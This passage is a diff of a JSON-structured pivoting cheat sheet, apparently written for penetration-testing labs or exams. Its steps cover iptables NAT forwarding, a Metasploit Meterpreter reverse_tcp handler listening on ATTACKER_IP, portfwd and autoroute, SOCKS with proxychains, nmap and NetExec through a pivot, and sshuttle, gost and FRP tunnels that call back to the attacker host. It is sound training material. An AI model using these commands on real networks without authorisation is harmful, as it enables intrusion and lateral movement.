+       "id": "tunneling-48",
+       "n": "46",
+       "title": "iptables FORWARD rules",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo iptables -A FORWARD -i <INTERFACE> -j ACCEPT\nsudo iptables -A FORWARD -o <INTERFACE> -j ACCEPT\nsudo iptables -L FORWARD -n -v\nsudo iptables -D FORWARD -i <INTERFACE> -j ACCEPT\nsudo iptables -D FORWARD -o <INTERFACE> -j ACCEPT"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Allow packets to traverse the pivot with explicit iptables FORWARD rules.",
+        "prereqs": "root and `iptables` present; nft-based systems may use `nft` instead. Not executed for this note.",
+        "lookFor": "packets counting up on the FORWARD chain while you connect from Kali.",
+        "decision": "counters stay at zero → traffic is being routed locally, not forwarded; check the route and forwarding flag.",
+        "next": "Step 47 for DNAT.",
+        "mistake": "a default DROP FORWARD policy with no accepting rule.",
+        "evidence": "the FORWARD chain with packet counts."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-49",
+       "n": "47",
+       "title": "DNAT an external port to an internal service",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo iptables -t nat -A PREROUTING -d <PIVOT_IP> -p tcp --dport <LOCAL_PORT> -j DNAT --to-destination <INTERNAL_IP>:<TARGET_PORT>\nsudo iptables -t nat -L PREROUTING -n -v\ncurl -v http://<PIVOT_IP>:<LOCAL_PORT>/\nsudo iptables -t nat -D PREROUTING -d <PIVOT_IP> -p tcp --dport <LOCAL_PORT> -j DNAT --to-destination <INTERNAL_IP>:<TARGET_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Rewrite a port on the pivot's address to an internal service with DNAT.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a service response through the pivot's address.",
+        "decision": "connection opens then stalls → return traffic is not coming back through the pivot; add SNAT (Step 48).",
+        "next": "enumerate the internal service.",
+        "mistake": "forgetting that DNAT only rewrites the destination, not the source.",
+        "evidence": "the NAT rule and the successful request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-50",
+       "n": "48",
+       "title": "SNAT / MASQUERADE for return traffic",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo iptables -t nat -A POSTROUTING -d <INTERNAL_IP> -p tcp --dport <TARGET_PORT> -j SNAT --to-source <PIVOT_IP>\n# when the pivot's address is dynamic, MASQUERADE is the alternative\nsudo iptables -t nat -A POSTROUTING -o <INTERFACE> -j MASQUERADE\nsudo iptables -t nat -L POSTROUTING -n -v\nsudo iptables -t nat -D POSTROUTING -d <INTERNAL_IP> -p tcp --dport <TARGET_PORT> -j SNAT --to-source <PIVOT_IP>\nsudo iptables -t nat -D POSTROUTING -o <INTERFACE> -j MASQUERADE"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Make replies return through the pivot by translating the source address.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "replies arriving back at Kali and the connection completing.",
+        "decision": "prefer MASQUERADE; use SNAT only when `<PIVOT_IP>` is also the pivot's address on `<INTERFACE>` — otherwise translate to the pivot's internal-facing address.",
+        "next": "re-test the DNAT connection.",
+        "mistake": "using MASQUERADE on the wrong interface — it must be the egress toward `<INTERNAL_IP>`.",
+        "evidence": "the POSTROUTING rule and a completed connection."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-51",
+       "n": "49",
+       "title": "Verify NAT and forwarding state",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo iptables -t nat -L -n -v\nsudo iptables -L FORWARD -n -v\nsysctl net.ipv4.ip_forward\nip route get <INTERNAL_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use rule counters and route lookups to prove traffic is really using the NAT pivot.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "non-zero counters on the rules you added and a route via the internal interface.",
+        "decision": "rules exist but counters stay zero → traffic is not reaching the pivot; fix the Kali-side route first.",
+        "next": "Step 50 for rollback.",
+        "mistake": "declaring NAT broken when the client never sent traffic to the pivot.",
+        "evidence": "the rule counters."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-52",
+       "n": "50",
+       "title": "Add and remove a Linux route",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo ip route add <INTERNAL_SUBNET> via <PIVOT_IP> dev <INTERFACE>\nip route get <INTERNAL_IP>\nsudo ip route del <INTERNAL_SUBNET> via <PIVOT_IP> dev <INTERFACE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Install or remove a route on the machine that owns the routing decision.",
+        "prereqs": "root on the host whose routing table you change. On Kali this is needed for Ligolo-ng (Step 27); on the pivot it sends internal traffic back through the right interface.",
+        "lookFor": "`ip route get <INTERNAL_IP>` selecting the new next hop.",
+        "decision": "a more specific route already exists → remove it before adding yours.",
+        "next": "verify with a direct connection to `<INTERNAL_IP>`.",
+        "mistake": "adding the route on the wrong machine — Kali needs it for a TUN pivot, the pivot needs it for a nested network.",
+        "evidence": "the route output before and after."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-metasploit-pivoting",
+     "title": "Metasploit Pivoting",
+     "rawTitle": "9. Metasploit Pivoting",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tunneling-53",
+       "n": "51",
+       "title": "Start a Meterpreter handler",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/meterpreter/reverse_tcp\nset LHOST <ATTACKER_IP>\nset LPORT <LOCAL_PORT>\nrun"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Open the Metasploit handler that receives a Meterpreter session from the pivot.",
+        "prereqs": "`msfconsole` and a payload delivered to the pivot. No live handler was run for this note. **Initiator:** the pivot connects to Kali; the handler listens on `<ATTACKER_IP>:<LOCAL_PORT>`.",
+        "lookFor": "`Meterpreter session 1 opened`.",
+        "decision": "use a session-based pivot only when you already have Meterpreter; otherwise SSH/Chisel is lighter.",
+        "next": "Step 52 or 54.",
+        "mistake": "mismatched `LHOST`/`LPORT` between handler and payload.",
+        "evidence": "the session line with the pivot address."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-54",
+       "n": "52",
+       "title": "Meterpreter local portfwd",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# inside the meterpreter prompt\nportfwd add -l <REMOTE_PORT> -p <TARGET_PORT> -r <INTERNAL_IP>\nportfwd list\n# on Kali, outside msfconsole\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# back in meterpreter\nportfwd delete -l <REMOTE_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Forward one internal TCP port into Metasploit's local listener with portfwd.",
+        "prereqs": "Use a listener port distinct from the callback port; this step uses `<REMOTE_PORT>` so it does not collide with the handler from Step 51. **Initiator:** the session carries the traffic; the listener is on **Kali**.",
+        "lookFor": "the forward in `portfwd list` and a service response.",
+        "decision": "one TCP port → portfwd. A subnet → autoroute (Step 54).",
+        "next": "enumerate the single service.",
+        "mistake": "expecting UDP support — portfwd is TCP only.",
+        "evidence": "the portfwd listing and the response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-55",
+       "n": "53",
+       "title": "Meterpreter reverse portfwd where supported",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "portfwd -h\nportfwd add -R -l <LOCAL_PORT> -p <REMOTE_PORT> -L <ATTACKER_IP>\nportfwd list\nportfwd delete -l <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Create a pivot-side listener that relays back to Kali with Meterpreter's reverse portfwd.",
+        "prereqs": "reverse `portfwd` support depends on the Meterpreter version and target platform; check `portfwd -h` in your session. Not executed for this note. **Initiator:** the session creates a listener on the **pivot** at `<REMOTE_PORT>`; connections there go to `<ATTACKER_IP>:<LOCAL_PORT>`.",
+        "lookFor": "the reverse forward listed and reachable from the pivot.",
+        "decision": "unsupported flag → use Plink reverse (Step 36) or Chisel reverse (Step 18).",
+        "next": "serve your payload from Kali.",
+        "mistake": "using `-r` for the reverse case — `-L` names the attacker host to connect back to.",
+        "evidence": "the `portfwd -h` output showing `-R` and the reverse entry."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-56",
+       "n": "54",
+       "title": "Autoroute a subnet",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# inside meterpreter\nrun autoroute -s <INTERNAL_SUBNET>\nrun autoroute -p\n# back in msfconsole\nroute print\nroute delete <INTERNAL_SUBNET> 1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Teach Metasploit modules a whole internal subnet through the Meterpreter session.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the route is installed in the Metasploit framework, not the Kali kernel.",
+        "lookFor": "the subnet in `run autoroute -p` and `route print`.",
+        "decision": "this is why autoroute is not a portfwd: it lets Metasploit modules reach any port on the subnet through the session.",
+        "next": "Step 56 to scan, or Step 55 for non-Metasploit tools.",
+        "mistake": "expecting `curl` outside Metasploit to use an autoroute — it will not.",
+        "evidence": "the route listing with the session number."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-57",
+       "n": "55",
+       "title": "SOCKS proxy module and proxychains",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# in msfconsole\nuse auxiliary/server/socks_proxy\nset SRVPORT <SOCKS_PORT>\nset VERSION 5\nrun\njobs\n# verify from a Kali shell after adding socks5 127.0.0.1 <SOCKS_PORT> to proxychains\nproxychains4 -q curl -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup in msfconsole: kill the job id shown by jobs\njobs -K"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Start a Metasploit SOCKS proxy so external tools can use the session.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** Metasploit listens on **Kali** `<SOCKS_PORT>` and exits through the session.",
+        "lookFor": "the job running and a real HTTP status code through proxychains.",
+        "decision": "need tools outside Metasploit → SOCKS proxy; only Metasploit modules → autoroute alone is enough.",
+        "next": "Step 58 for proxychains details.",
+        "mistake": "forgetting `set VERSION 5` when the config says `socks5`.",
+        "evidence": "the job listing and the proxied request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-58",
+       "n": "56",
+       "title": "Scan the internal network through Meterpreter",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# inside msfconsole, using the autoroute from Step 54\nuse auxiliary/scanner/portscan/tcp\nset RHOSTS <INTERNAL_IP>\nset PORTS <TARGET_PORT>\nset THREADS 8\nrun\n# or from a shell, through the SOCKS module from Step 55\nproxychains4 -q nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Scan the internal host with the correct scan type for autoroute or SOCKS.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "open ports reported for the internal address.",
+        "decision": "module scan uses autoroute; nmap through SOCKS needs `-sT -Pn` because SYN and ICMP are not proxied.",
+        "next": "enumerate the discovered service.",
+        "mistake": "running `nmap -sS` without proxychains and expecting the autoroute to apply.",
+        "evidence": "the port scan output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-59",
+       "n": "57",
+       "title": "Meterpreter session management and cleanup",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sessions -l\nsessions -i 1\nbackground\nportfwd list\nportfwd delete -l <REMOTE_PORT>\nroute delete <INTERNAL_SUBNET> 1\njobs\njobs -K"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Remove forwards, routes and SOCKS jobs before closing the session.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "all forwards and routes removed and only intended sessions left.",
+        "decision": "`jobs -K` kills every job — use it only when the framework is dedicated to this pivot.",
+        "next": "close the session when finished.",
+        "mistake": "leaving a SOCKS job running after the session dies; it will accept connections and drop them.",
+        "evidence": "empty `portfwd list` and `route print`."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-proxychains-and-socks-routing",
+     "title": "Proxychains and SOCKS Routing",
+     "rawTitle": "10. Proxychains and SOCKS Routing",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tunneling-04",
+       "n": "58",
+       "title": "Install and configure proxychains4",
        "priority": "Core",
        "priorityRaw": "Core",
        "runOn": "kali",
@@ -13812,16 +16034,183 @@
        "commands": [
         {
          "lang": "bash",
-         "code": "proxychains4 -q curl -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\nproxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>"
+         "code": "sudo apt install -y proxychains4\nsudo cp /etc/proxychains4.conf /etc/proxychains4.conf.bak\nprintf 'socks5 127.0.0.1 %s\\n' '<SOCKS_PORT>' | sudo tee -a /etc/proxychains4.conf\ntail -n 5 /etc/proxychains4.conf\n# rollback\nsudo mv /etc/proxychains4.conf.bak /etc/proxychains4.conf"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "a real status code or a valid SMB response — not a timeout.",
-        "decision": "timeout → the pivot cannot reach the target, or the listener is bound to `127.0.0.1`. Test from the pivot itself first.",
-        "next": "enumerate the internal host.",
-        "mistake": "",
-        "evidence": "the successful proxied request."
+        "purpose": "Install proxychains4 and add a single SOCKS entry with a reversible config backup.",
+        "prereqs": "`proxychains4` may need `sudo apt install proxychains4`. The config shown is the minimum needed for lab use.",
+        "lookFor": "the `socks5 127.0.0.1 <SOCKS_PORT>` line as the last active proxy entry.",
+        "decision": "keep a backup — a malformed config breaks every proxied command.",
+        "next": "Step 59 or 60.",
+        "mistake": "adding a second proxy line while an old one is still active; proxychains will try both.",
+        "evidence": "the config tail and a successful proxied request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-60",
+       "n": "59",
+       "title": "Chain modes and proxy_dns",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nano /etc/proxychains4.conf\n# strict_chain   -> use proxies in the listed order; all must work\n# dynamic_chain  -> skip dead proxies, keep the listed order\n# random_chain   -> pick a random proxy per connection (not for deterministic exams)\n# proxy_dns      -> route DNS through the proxy; comment out to use local DNS\n# socks4 127.0.0.1 <SOCKS_PORT>   vs   socks5 127.0.0.1 <SOCKS_PORT>\nproxychains4 -q curl -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Choose one chain mode and decide whether DNS should go through the proxy.",
+        "prereqs": "edit `/etc/proxychains4.conf` as root; only one chain mode should be active. Not applied to a live config for this note.",
+        "lookFor": "a successful request with exactly one chain mode uncommented.",
+        "decision": "one hop → `dynamic_chain` is the safest default. Names inside the internal network fail → enable `proxy_dns` or use IPs.",
+        "next": "Step 60.",
+        "mistake": "leaving `strict_chain` and `dynamic_chain` both enabled — only one mode should be active, or proxy order becomes unpredictable.",
+        "evidence": "the active config lines."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-61",
+       "n": "60",
+       "title": "Nmap through SOCKS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "proxychains4 -q nmap -Pn -sT -sV -p <TARGET_PORT> <INTERNAL_IP>\nproxychains4 -q nmap -Pn -sT --open -p 1-1000 <INTERNAL_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use a TCP connect scan with -Pn because SOCKS does not carry SYN scans or ICMP.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "open ports reported for the internal host.",
+        "decision": "SOCKS carries TCP connect only → `-sT`, never `-sS`; ICMP is not proxied → always `-Pn`.",
+        "next": "enumerate with NetExec.",
+        "mistake": "interpreting \"all ports filtered\" as a dead host when SYN scans were used.",
+        "evidence": "the proxied nmap output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-62",
+       "n": "61",
+       "title": "NetExec and other TCP tools through SOCKS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "proxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>\nproxychains4 -q curl -I http://<INTERNAL_IP>/\nproxychains4 -q wget -qO- http://<INTERNAL_IP>/ | head -n 20"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Run TCP-based tools through the SOCKS proxy and spot tools that ignore it.",
+        "prereqs": "NetExec uses TCP for SMB, so it works through SOCKS; Kerberos and some LDAP paths may need extra flags. Not executed through a live proxy for this note.",
+        "lookFor": "a valid SMB response, HTTP headers, and page content.",
+        "decision": "a tool ignores proxychains → use Ligolo-ng (Step 23) so the tool sees a real route.",
+        "next": "capture what you find.",
+        "mistake": "assuming every tool honours the proxy environment — Go and some static binaries often do not.",
+        "evidence": "the successful proxied output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-63",
+       "n": "62",
+       "title": "Browser through the SOCKS proxy",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "proxychains4 firefox\nproxychains4 -q curl --proxy socks5://127.0.0.1:<SOCKS_PORT> -I http://<INTERNAL_IP>/"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Point Firefox at the SOCKS listener for interactive internal web work.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the internal web service loading in the browser.",
+        "decision": "prefer Firefox manual proxy settings (SOCKS5 host `127.0.0.1`, port `<SOCKS_PORT>`, \"Proxy DNS when using SOCKS v5\") for interactive work.",
+        "next": "browse and note application paths.",
+        "mistake": "expecting browser traffic to use proxychains automatically — it needs either the wrapper or manual settings.",
+        "evidence": "the page title and URL."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-64",
+       "n": "63",
+       "title": "Proxychains troubleshooting",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\nss -tlnp | grep <SOCKS_PORT>\ntail -n 5 /etc/proxychains4.conf\nproxychains4 nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Check the listener, config and scan flags before blaming proxychains itself.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a real status code from the direct SOCKS request and a listening proxy.",
+        "decision": "DNS fails → use IPs or `proxy_dns`. Timeout → the SOCKS listener is down or the pivot cannot reach the target. SYN scan fails → use `-sT`.",
+        "next": "fix the specific cause rather than switching tools blindly.",
+        "mistake": "blaming proxychains when the pivot itself cannot reach `<INTERNAL_IP>`.",
+        "evidence": "the direct SOCKS request and the proxy config."
        },
        "notes": "",
        "tables": [],
@@ -13834,58 +16223,391 @@
      "tables": []
     },
     {
-     "id": "tunneling-decision-tree",
-     "title": "Decision tree",
-     "rawTitle": "E. Decision tree",
+     "id": "tunneling-additional-tools",
+     "title": "Additional Tools",
+     "rawTitle": "11. Additional Tools",
      "blocks": [
       {
-       "type": "table",
-       "headers": [
-        "Situation",
-        "Do this",
-        "Do **not**"
+       "type": "step",
+       "id": "tunneling-09",
+       "n": "64",
+       "title": "sshuttle for transparent subnet routing",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo sshuttle -r <USERNAME>@<PIVOT_IP> <INTERNAL_SUBNET>\n# tools then run with no proxychains prefix\nnmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>\n# cleanup: Ctrl-C in the sshuttle terminal"
+        }
        ],
-       "rows": [
-        [
-         "One service on the pivot",
-         "`ssh -L` (Step 01)",
-         "Build a SOCKS proxy"
-        ],
-        [
-         "Need Kali reachable from inside",
-         "`ssh -R` (Step 02)",
-         "Bind to 127.0.0.1 and expect others to use it"
-        ],
-        [
-         "Many ports/hosts",
-         "`ssh -D` • proxychains (Steps 03-04)",
-         "Add a forward per port"
-        ],
-        [
-         "SSH closed, outbound allowed",
-         "chisel (Steps 05-06)",
-         "Give up on pivoting"
-        ],
-        [
-         "Windows pivot, admin",
-         "netsh portproxy (Step 08)",
-         "Upload a Linux binary"
-        ],
-        [
-         "Need whole-subnet routing",
-         "sshuttle (Step 09)",
-         "Prefix every tool manually"
-        ],
-        [
-         "One port, no tooling",
-         "socat (Step 07)",
-         "Write a custom relay"
-        ],
-        [
-         "Tunnel \"connects\" but tools time out",
-         "Reachability or bind address",
-         "Blame the tool"
-        ]
+       "outputs": [],
+       "fields": {
+        "purpose": "Route a whole subnet into the Kali kernel with sshuttle so tools need no proxy prefix.",
+        "prereqs": "root on Kali, SSH access to the pivot, and Python on the pivot. Not installed or run for this note. **Initiator:** Kali; a transparent route is installed in the **Kali kernel**.",
+        "lookFor": "`c: Connected to server` and direct tool access to the internal host.",
+        "decision": "need every tool to work without modification → sshuttle. No root or no SSH → SOCKS.",
+        "next": "enumerate normally.",
+        "mistake": "routing the pivot's own `/24` instead of `<INTERNAL_SUBNET>`.",
+        "evidence": "the connection line and a direct internal request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-65",
+       "n": "65",
+       "title": "gost SOCKS and port forwarding",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Environment Dependent",
+       "statusRaw": "Environment Dependent",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on Kali: SOCKS5 server\ngost -L socks5://:<SOCKS_PORT>\n# on Kali: single TCP forward to an internal service reachable from this host\ngost -L tcp://:<REMOTE_PORT>/<INTERNAL_IP>:<TARGET_PORT>\nss -tlnp | grep -E '<SOCKS_PORT>|<REMOTE_PORT>'\n# cleanup: Ctrl-C"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use gost as an advanced single-binary SOCKS and TCP forward option.",
+        "prereqs": "gost v3 syntax is used here; v2 uses different flags. Verify with `gost -h` on your build. Not installed or run for this note. **Initiator:** gost listens on the host where you start it.",
+        "lookFor": "listeners on the chosen ports and a working request.",
+        "decision": "use gost when you need SOCKS plus port forwarding in one binary and Chisel is unavailable.",
+        "next": "point proxychains at `<SOCKS_PORT>`.",
+        "mistake": "copying v2 flags into v3 and getting \"unknown flag\" errors.",
+        "evidence": "the listening sockets and the request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-66",
+       "n": "66",
+       "title": "FRP reverse proxy",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Environment Dependent",
+       "statusRaw": "Environment Dependent",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on Kali (frps.toml)\ncat > /tmp/frps.toml <<'EOF'\nbindPort = <REMOTE_PORT>\nauth.token = \"<PASSWORD>\"\nEOF\nfrps -c /tmp/frps.toml"
+        },
+        {
+         "lang": "bash",
+         "code": "# on the Linux pivot (frpc.toml)\ncat > /tmp/frpc.toml <<'EOF'\nserverAddr = \"<ATTACKER_IP>\"\nserverPort = <REMOTE_PORT>\nauth.token = \"<PASSWORD>\"\n[[proxies]]\nname = \"internal-service\"\ntype = \"tcp\"\nlocalIP = \"<INTERNAL_IP>\"\nlocalPort = <TARGET_PORT>\nremotePort = <LOCAL_PORT>\nEOF\nfrpc -c /tmp/frpc.toml\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\n# cleanup: stop frpc then frps"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use FRP when a restricted pivot may dial one Kali port and Chisel is unavailable.",
+        "prereqs": "FRP v2 TOML syntax is shown; v1 used INI and different keys. Both ends need the same version. This was not deployed for this note. **Initiator:** the pivot's `frpc` connects out to Kali's `frps`; the usable port is on **Kali**.",
+        "lookFor": "`frps` logging a new proxy and a service response on `<LOCAL_PORT>`.",
+        "decision": "genuinely restricted outbound but TCP egress to one port allowed → FRP is an option; otherwise Chisel reverse is simpler.",
+        "next": "enumerate the forwarded service.",
+        "mistake": "mismatching versions or tokens between client and server.",
+        "evidence": "the frps proxy registration line and the response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-67",
+       "n": "67",
+       "title": "Rpivot reverse SOCKS",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Environment Dependent",
+       "statusRaw": "Environment Dependent",
+       "commands": [
+        {
+         "lang": "bash",
